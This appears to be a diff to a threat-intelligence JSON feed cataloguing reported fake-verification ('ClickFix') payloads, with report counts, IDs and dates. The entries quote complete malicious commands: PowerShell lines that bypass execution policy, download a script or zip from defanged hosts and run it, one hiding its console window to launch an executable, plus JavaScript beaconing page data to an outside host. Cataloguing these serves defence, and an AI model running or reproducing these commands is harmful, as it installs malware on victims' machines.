@@ -632,6 +632,23 @@
     ]
   },
   {
+    "Pattern": "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f '<URL>';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"<URL>\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg.page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
+    "DistinctPayloadCount": 3,
+    "ReportCount": 3,
+    "FirstSeen": "2026-11-29T16:17:35.813000+00:00",
+    "LastSeen": "2026-12-03T02:55:39.751000+00:00",
+    "ReportIds": [
+      "cmx21lsla00v20oml76kn6yk8",
+      "cmx3d28mj0xfz0omlx6rtr29o",
+      "cmx6ypwnr0dkc0oml6lass6cj"
+    ],
+    "PayloadExamples": [
+      "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/MJnBK';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
+      "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/ep3lP';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
+      "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/sCneA';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i"
+    ]
+  },
+  {
     "Pattern": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e",
     "DistinctPayloadCount": 3,
     "ReportCount": 3,
@@ -666,21 +683,6 @@
     ]
   },
   {
-    "Pattern": "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f '<URL>';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"<URL>\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg.page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 2,
-    "FirstSeen": "2026-11-29T16:17:35.813000+00:00",
-    "LastSeen": "2026-11-30T14:26:05.056000+00:00",
-    "ReportIds": [
-      "cmx21lsla00v20oml76kn6yk8",
-      "cmx3d28mj0xfz0omlx6rtr29o"
-    ],
-    "PayloadExamples": [
-      "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/MJnBK';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
-      "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/ep3lP';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i"
-    ]
-  },
-  {
     "Pattern": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"; exit",
     "DistinctPayloadCount": 2,
     "ReportCount": 2,
@@ -698,13 +700,10 @@
   {
     "Pattern": "$url = \"<URL>\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 31,
-    "FirstSeen": "2026-11-26T02:45:00.010000+00:00",
+    "ReportCount": 28,
+    "FirstSeen": "2026-11-26T03:16:37.060000+00:00",
     "LastSeen": "2026-11-26T17:12:23.951000+00:00",
     "ReportIds": [
-      "cmwwy98ei0add0omlap6z4hor",
-      "cmwwybvod0agb0omloac6ivot",
-      "cmwwyib3y0aqw0omlw31agzle",
       "cmwwzdw5g0bbh0omll7tl79gs",
       "cmwwzfb210be50oml4tqjzwhi",
       "cmwwzxhdm0bx10omlwpl054pt",
